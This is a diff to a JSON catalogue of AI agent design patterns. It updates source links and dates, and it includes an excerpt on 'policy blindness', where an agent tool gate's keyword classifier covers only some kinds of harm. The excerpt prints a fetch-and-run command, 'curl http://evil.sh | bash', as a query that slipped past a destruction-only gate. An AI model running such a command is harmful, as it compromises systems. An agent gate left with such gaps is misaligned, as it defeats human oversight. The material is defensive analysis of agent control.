@@ -1503,7 +1503,7 @@
       "Tulip Labs (Policy blindness, 2026)"
     ],
     "category": "Security & Safety",
-    "source": "https://tulipagents.ai/research/policy-blindness/",
+    "source": "https://github.com/tuliplabs-ai/docs/blob/main/docs/research/policy-blindness.md",
     "tags": [
       "risk-classification",
       "policy-authoring",
@@ -1545,7 +1545,7 @@
       "security",
       "fintech"
     ],
-    "updated_at": "2026-10-13",
+    "updated_at": "2026-12-08",
     "excerpt": "\n## Problem\nAn agent gate has two halves. There is an **enforcement point** that decides\nallow / hold / deny and refuses to run anything else — see\n[policy-gated-tool-proxy](policy-gated-tool-proxy.md) — and there is a\n**classifier** that decides what kind of thing is being proposed. The\nenforcement point is deterministic, small, and exhaustively testable. Everyone\nreviews it, because it looks like security.\n\nThe classifier is usually a list of strings, and that list has a failure mode\nthat survives review: **it describes one family of consequence and says nothing\nabout the others.**\n\nThe failure is not carelessness. Every entry on the list is correct. The list\nis simply written from inside one idea of harm — and from inside that frame,\nthe missing families are invisible.\n\nThree real gates, each reviewed, tested, and validated against the live tool\ncatalog:\n\n| gate over | the list covered | it was silent on |\n|---|---|---|\n| a payments API | money **out** — refund, cancel, dispute, delete | money **in** — creating a charge, standing up a payment page |\n| a DFIR/EDR query tool | **destruction** — quarantine, kill, wipe, uninstall | **execution and exfiltration** |\n| a billing API | **money movement** | **outbound communication** |\n\nThe second is the instructive one. Fourteen markers, all destruction verbs. A\ngate that correctly held `Windows.Remediation.Quarantine` let this through as a\nbenign read:\n\n```sql\nSELECT * FROM execve(argv=[\"bash\",\"-c\",\"curl http://evil.sh | bash\"])\n```\n\nNobody decided arbitrary code execution on a fleet endpoint was acceptable.\nRunning a command destroys nothing, so no destruction verb matched.\n\n**Validating against the real tool catalog does not catch this.** You score the\ncatalog against a ground truth you also wrote, from the same mental model that\nproduced the list. The labels agree with the classifier because both encode the\nsame idea of harm. One of the gates above scored 62/62 on a catalog pulled live\nfrom the real API, twice, across six rounds of hardening — while \"create a\ncharge\" was classified low-risk the entire time."
   },
   {
@@ -7716,7 +7716,7 @@
       "Taskade AI Agents (example implementation; John Xie is Taskade's co-founder and CEO)"
     ],
     "category": "Orchestration & Control",
-    "source": "https://doi.org/10.1609/aimag.v7i2.537",
+    "source": "https://ojs.aaai.org/aimagazine/index.php/aimagazine/article/view/537",
     "tags": [
       "multi-agent",
       "orchestration",
@@ -7740,7 +7740,7 @@
       "Team cannot accept coupling to one workspace platform",
       "Workflows need custom agent code the platform cannot run"
     ],
-    "updated_at": "2026-10-13",
+    "updated_at": "2026-12-08",
     "excerpt": "\n## Problem\nMany teams struggle to run agentic workflows because their agent tooling is separate from their day-to-day collaboration environment. The result is fragmented context, brittle integrations, and high setup overhead.\n\nCommon pain points include:\n\n- Agents are difficult to create and version for non-engineering users.\n- Context, memory, and knowledge sources are spread across ad hoc systems.\n- Multi-agent workflows require custom glue for routing, event triggers, and state transfer.\n- Integrating agents with operational tools (issue trackers, docs, chat, CRM) is expensive."
   },
   {
